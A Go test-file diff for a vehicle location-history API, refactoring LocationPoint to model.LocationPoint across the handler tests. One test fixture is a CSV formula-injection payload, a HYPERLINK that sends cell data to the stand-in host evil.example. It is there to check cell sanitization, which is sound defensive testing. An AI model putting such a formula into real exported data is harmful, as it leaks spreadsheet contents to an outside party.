@@ -13,19 +13,20 @@ import (
 	"testing"
 	"time"
 
+	"github.com/OneBusAway/vehicle-positions/internal/model"
 	"github.com/stretchr/testify/assert"
 	"github.com/stretchr/testify/require"
 )
 
 type mockLocationHistoryLister struct {
-	points        []LocationPoint
+	points        []model.LocationPoint
 	err           error
 	capturedFrom  int64
 	capturedTo    int64
 	capturedLimit int
 }
 
-func (m *mockLocationHistoryLister) GetLocationHistory(_ context.Context, _ string, from, to int64, limit int) ([]LocationPoint, error) {
+func (m *mockLocationHistoryLister) GetLocationHistory(_ context.Context, _ string, from, to int64, limit int) ([]model.LocationPoint, error) {
 	m.capturedFrom = from
 	m.capturedTo = to
 	m.capturedLimit = limit
@@ -57,7 +58,7 @@ func newHistoryRequest(vehicleID string, query string) *http.Request {
 func TestHandleGetLocationHistory_Success(t *testing.T) {
 	now := time.Now().UTC()
 	lister := &mockLocationHistoryLister{
-		points: []LocationPoint{
+		points: []model.LocationPoint{
 			{
 				Latitude: -1.29, Longitude: 36.82,
 				Bearing: float64ptr(180.0), Speed: float64ptr(8.5), Accuracy: float64ptr(12.0),
@@ -91,7 +92,7 @@ func TestHandleGetLocationHistory_Success(t *testing.T) {
 func TestHandleGetLocationHistory_CSV(t *testing.T) {
 	now := time.Now().UTC()
 	lister := &mockLocationHistoryLister{
-		points: []LocationPoint{
+		points: []model.LocationPoint{
 			{
 				Latitude: -1.29, Longitude: 36.82,
 				Bearing: float64ptr(180.0), Speed: float64ptr(8.5), Accuracy: float64ptr(12.0),
@@ -125,7 +126,7 @@ func TestHandleGetLocationHistory_CSV(t *testing.T) {
 }
 
 func TestHandleGetLocationHistory_DefaultParams(t *testing.T) {
-	lister := &mockLocationHistoryLister{points: make([]LocationPoint, 0)}
+	lister := &mockLocationHistoryLister{points: make([]model.LocationPoint, 0)}
 	checker := &mockVehicleChecker{exists: true}
 	handler := handleGetLocationHistory(lister, checker)
 
@@ -143,7 +144,7 @@ func TestHandleGetLocationHistory_DefaultParams(t *testing.T) {
 }
 
 func TestHandleGetLocationHistory_EmptyHistory(t *testing.T) {
-	lister := &mockLocationHistoryLister{points: make([]LocationPoint, 0)}
+	lister := &mockLocationHistoryLister{points: make([]model.LocationPoint, 0)}
 	checker := &mockVehicleChecker{exists: true}
 	handler := handleGetLocationHistory(lister, checker)
 
@@ -212,7 +213,7 @@ func TestHandleGetLocationHistory_VehicleIDTooLong(t *testing.T) {
 
 	for _, tt := range tests {
 		t.Run(tt.name, func(t *testing.T) {
-			lister := &mockLocationHistoryLister{points: make([]LocationPoint, 0)}
+			lister := &mockLocationHistoryLister{points: make([]model.LocationPoint, 0)}
 			checker := &mockVehicleChecker{exists: true}
 			handler := handleGetLocationHistory(lister, checker)
 
@@ -328,7 +329,7 @@ func TestHandleGetLocationHistory_CheckerError(t *testing.T) {
 
 func TestHandleGetLocationHistory_NullableFieldsJSON(t *testing.T) {
 	lister := &mockLocationHistoryLister{
-		points: []LocationPoint{
+		points: []model.LocationPoint{
 			{Latitude: 1.0, Longitude: 2.0, Bearing: nil, Speed: nil, Accuracy: nil, Timestamp: time.Now().Unix(), ReceivedAt: time.Now()},
 			{Latitude: 3.0, Longitude: 4.0, Bearing: float64ptr(0), Speed: float64ptr(0), Accuracy: float64ptr(0), Timestamp: time.Now().Unix() - 60, ReceivedAt: time.Now()},
 		},
@@ -357,7 +358,7 @@ func TestHandleGetLocationHistory_NullableFieldsJSON(t *testing.T) {
 
 func TestHandleGetLocationHistory_CSVNullableFields(t *testing.T) {
 	lister := &mockLocationHistoryLister{
-		points: []LocationPoint{
+		points: []model.LocationPoint{
 			{Latitude: 1.0, Longitude: 2.0, Bearing: nil, Speed: nil, Accuracy: nil, Timestamp: 1752566400, ReceivedAt: time.Now()},
 		},
 	}
@@ -378,7 +379,7 @@ func TestHandleGetLocationHistory_CSVNullableFields(t *testing.T) {
 }
 
 func TestHandleGetLocationHistory_BoundaryLimit(t *testing.T) {
-	lister := &mockLocationHistoryLister{points: make([]LocationPoint, 0)}
+	lister := &mockLocationHistoryLister{points: make([]model.LocationPoint, 0)}
 	checker := &mockVehicleChecker{exists: true}
 	handler := handleGetLocationHistory(lister, checker)
 
@@ -436,7 +437,7 @@ func TestSanitizeCSVCell(t *testing.T) {
 func TestHandleGetLocationHistory_CSVFormulaInjection(t *testing.T) {
 	now := time.Now().UTC()
 	lister := &mockLocationHistoryLister{
-		points: []LocationPoint{
+		points: []model.LocationPoint{
 			{Latitude: 1, Longitude: 2, Timestamp: now.Unix(), TripID: `=HYPERLINK("https://evil.example/?d="&A1,"open")`, ReceivedAt: now},
 			{Latitude: 1, Longitude: 2, Timestamp: now.Unix() - 60, TripID: "+SUM(A1:A9)", ReceivedAt: now},
 			{Latitude: 1, Longitude: 2, Timestamp: now.Unix() - 120, TripID: "-2+3", ReceivedAt: now},
@@ -466,7 +467,7 @@ func TestHandleGetLocationHistory_CSVFormulaInjection(t *testing.T) {
 
 func TestHandleGetLocationHistory_HasMore(t *testing.T) {
 	now := time.Now().UTC()
-	points := []LocationPoint{
+	points := []model.LocationPoint{
 		{Latitude: 1, Longitude: 2, Timestamp: now.Unix(), ReceivedAt: now},
 		{Latitude: 3, Longitude: 4, Timestamp: now.Unix() - 60, ReceivedAt: now},
 		{Latitude: 5, Longitude: 6, Timestamp: now.Unix() - 120, ReceivedAt: now},
@@ -543,7 +544,7 @@ func TestHandleGetLocationHistory_HasMore(t *testing.T) {
 }
 
 func TestHandleGetLocationHistory_ToOnly(t *testing.T) {
-	lister := &mockLocationHistoryLister{points: make([]LocationPoint, 0)}
+	lister := &mockLocationHistoryLister{points: make([]model.LocationPoint, 0)}
 	checker := &mockVehicleChecker{exists: true}
 	handler := handleGetLocationHistory(lister, checker)
 
